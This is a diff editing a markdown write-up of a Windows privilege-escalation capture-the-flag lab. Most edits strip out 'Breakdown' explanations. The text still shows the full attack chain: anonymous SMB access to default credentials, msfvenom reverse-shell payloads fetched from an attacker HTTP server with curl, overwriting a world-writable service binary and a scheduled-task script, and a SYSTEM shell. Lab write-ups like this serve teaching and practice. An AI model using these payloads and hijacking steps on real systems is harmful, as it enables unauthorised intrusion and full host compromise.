@@ -8,30 +8,7 @@ Access via: `10.114.173.211`
 
 ## Initial Enumeration
 
-```shell
-┌──(—REDACTED—㉿kali)-[~]
-└─$ sudo nmap 10.114.173.211 -p135,139,445,3389,5985
-
-Starting Nmap 7.991 ( https://nmap.org ) at 2026-11-15 14:54 +0200
-Nmap scan report for 10.114.173.211
-Host is up (0.035s latency).
-
-PORT     STATE SERVICE
-135/tcp  open  msrpc
-139/tcp  open  netbios-ssn
-445/tcp  open  microsoft-ds
-3389/tcp open  ms-wbt-server
-5985/tcp open  wsman
-
-Nmap done: 1 IP address (1 host up) scanned in 0.67 seconds
-```
-
-**Breakdown:**
-
-- `sudo nmap 10.114.173.211` scans the target with root privileges
-- `-p135,139,445,3389,5985` restricts the scan to the common Windows ports: RPC, SMB (two ports), RDP, and WinRM
-
-Followed up with version and script detection on those same ports:
+I first ran a full-port scan (which I had neglected to copy during my engagement), and then followed up with version and script detection on those same ports:
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
@@ -76,12 +53,6 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 17.44 seconds
 ```
 
-**Breakdown:**
-
-- same target and ports as above
-- `-sV` service/version detection
-- `-sC` default safe script set
-
 Confirmed Windows Server underneath (hostname `PRIVESC`), SMB with signing not enforced, and no useful hints in the RDP certificate beyond the hostname.
 
 Checked what SMB had to offer:
@@ -100,10 +71,6 @@ Reconnecting with SMB1 for workgroup listing.
 do_connect: Connection to 10.114.173.211 failed (Error NT_STATUS_RESOURCE_NAME_NOT_FOUND)
 Unable to connect with SMB1 -- no workgroup available
 ```
-
-**Breakdown:**
-
-- `smbclient -L //10.114.173.211 -N` lists available shares with a null/anonymous session
 
 `Public` stood out as the one non-administrative share. Connected to it:
 
@@ -132,33 +99,20 @@ Password : Password1!
 Please change your password after first login.
 ```
 
-**Breakdown:**
-
-- `smbclient //10.114.173.211/Public -N` connects directly to the `Public` share anonymously
-- `ls` lists the share's contents
-- `get welcome.txt` downloads the file
-- `!cat welcome.txt` runs `cat` locally on the downloaded copy
-
-A default-credentials notice sitting in a public share — `thmuser` / `Password1!`.
+A default-credentials notice sitting in a public share—`thmuser` / `Password1!`.
 
 ## Foothold via SMB Credentials — thmuser
+
+Tried signing in via RDP with those credentials.
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
 └─$ xfreerdp /u:thmuser /p:Password1! /v:10.114.173.211 /dynamic-resolution /f  
 ```
 
-**Breakdown:**
-
-- `xfreerdp` an open-source RDP client
-- `/u:thmuser` the username
-- `/p:Password1!` the password
-- `/v:10.114.173.211` the target to connect to
-- `/dynamic-resolution` resizes the remote session if the local window is resized
-- `/f` opens the session in full screen
-
 ![RDP login screen for thmuser showing the User Profile Service loading message.](./img/jump-rdp-thmuser-login.png)
 
+It worked.
 ### Question — What are the contents of flag1.txt?
 
 ```
@@ -173,16 +127,11 @@ C:\Users\thmuser.PRIVESC>type C:\Users\thmuser\Desktop\flag1.txt
 —REDACTED—
 ```
 
-**Breakdown:**
-
-- `where /R C:\ flag1.txt` recursively searches `C:\` for a file named `flag1.txt`
-- `type C:\Users\thmuser\Desktop\flag1.txt` prints its contents
-
 **Answer:** `—REDACTED—`
 
 ## Lateral Movement to notadmin
 
-Checked the Winlogon registry key, since misconfigured autologon settings are a classic place for plaintext credentials to leak:
+Checked the Winlogon registry key, since misconfigured autologon settings are a common place for plaintext credentials to leak:
 
 ```shell
 PS C:\Users\thmuser.PRIVESC> reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
@@ -275,7 +224,7 @@ Successfully processed 1 files; Failed processing 0 files
 
 **Breakdown:**
 
-- `icacls C:\Windows\THMSVC\svc.exe` lists the file's access control entries — `Everyone:(F)` means literally any account has full control over this file, inherited permissions aside
+- `icacls C:\Windows\THMSVC\svc.exe` lists the file's access control entries—`Everyone:(F)` means literally any account has full control over this file, inherited permissions aside
 
 That's a straightforward binary swap. Built a reverse shell and served it over HTTP:
 
@@ -297,12 +246,6 @@ Saved as: svc.exe
 
 Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
 ```
-
-**Breakdown:**
-
-- `msfvenom -p windows/x64/shell_reverse_tcp LHOST=—REDACTED— LPORT=4444 -f exe-service -o svc.exe` generates a plain (unencoded) reverse-shell payload, built as a Windows service executable, saved as `svc.exe`
-- `python3 -m http.server 8000` serves the current directory over HTTP on port 8000, as a quick way to get the payload onto the target
-
 Pulled it straight onto the target, overwriting the real service binary in place:
 
 ```shell
@@ -313,11 +256,7 @@ C:\Windows\system32>curl http://—REDACTED—:8000/svc.exe -o "C:\Windows\THMSV
 100  5632  100  5632    0     0   5632      0  0:00:01 --:--:--  0:00:01 72205
 ```
 
-**Breakdown:**
-
-- `curl http://—REDACTED—:8000/svc.exe -o "C:\Windows\THMSVC\svc.exe"` downloads the file and writes it directly to the service's binary path, overwriting the original
-
-Set up a listener before starting the service this time, then started it:
+Set up a listener before starting the service, then started it:
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
@@ -371,7 +310,7 @@ C:\Windows\system32>type C:\Users\svcadmin\Desktop\flag3.txt
 
 ## Privilege Escalation to SYSTEM
 
-Switched to `rlwrap` on top of the netcat listener for a shell with command history and line editing, rather than plain `nc`:
+Switched to `rlwrap` on top of the netcat listener for a shell with command history and line editing:
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
@@ -385,11 +324,7 @@ Microsoft Windows [Version 10.0.17763.1821]
 C:\Windows\system32>
 ```
 
-**Breakdown:**
-
-- `rlwrap` wraps another command (here `nc`) with GNU readline support, giving the session arrow-key history and basic line editing that a raw netcat connection doesn't provide on its own
-
-Had a look around `C:\Windows\Tasks`, a natural place for scheduled-task scripts:
+Had a look around `C:\Windows\Tasks`:
 
 ```shell
 C:\Windows\Tasks>dir
@@ -413,7 +348,7 @@ C:\Windows\Tasks>type cleanup.bat
 del /Q /F "%TEMP%\*.tmp" 2>nul
 ```
 
-A batch script that just clears temp files — the kind of thing a scheduled task runs periodically. Checked who can modify it:
+Found a batch script that just clears temp files. Checked who can modify it:
 
 ```shell
 C:\Windows\Tasks>icacls cleanup.bat
@@ -426,7 +361,7 @@ cleanup.bat BUILTIN\Users:(I)(RX)
 Successfully processed 1 files; Failed processing 0 files
 ```
 
-`svcadmin` has Modify rights `(M)` on this file — enough to overwrite it. Pointed it at a payload instead:
+`svcadmin` has Modify rights `(M)` on this file, which is enough to overwrite it. Pointed it at a payload instead:
 
 ```shell
 C:\Windows\Tasks>cmd /c "echo C:\Windows\Tasks\shell.exe > C:\Windows\Tasks\cleanup.bat"
@@ -466,7 +401,7 @@ C:\Windows\Tasks>curl http://—REDACTED—:8080/shell.exe -o shell.exe
 
 **Breakdown:**
 
-- `msfvenom -p windows/x64/shell_reverse_tcp LHOST=—REDACTED— LPORT=12345 -f exe > shell.exe` this time outputs a plain standalone `.exe` rather than a service wrapper, since this one's meant to be launched by the scheduled task directly, not registered as a service
+- `msfvenom -p windows/x64/shell_reverse_tcp LHOST=—REDACTED— LPORT=12345 -f exe > shell.exe` outputs a plain standalone `.exe`, since this one's meant to be launched by the scheduled task directly, not registered as a service
 - `curl http://—REDACTED—:8080/shell.exe -o shell.exe` downloads it into the current directory, `C:\Windows\Tasks`
 
 Set up a listener and waited for whatever runs `cleanup.bat` to fire:
@@ -480,7 +415,7 @@ connect to [—REDACTED—] from (UNKNOWN) [10.114.173.211] 50197
 Microsoft Windows [Version 10.0.17763.1821]
 (c) 2018 Microsoft Corporation. All rights reserved.
 
-C:\Windows\system32>C:\Windows\system32>whoami
+C:\Windows\system32>whoami
 
 nt authority\system
 ```
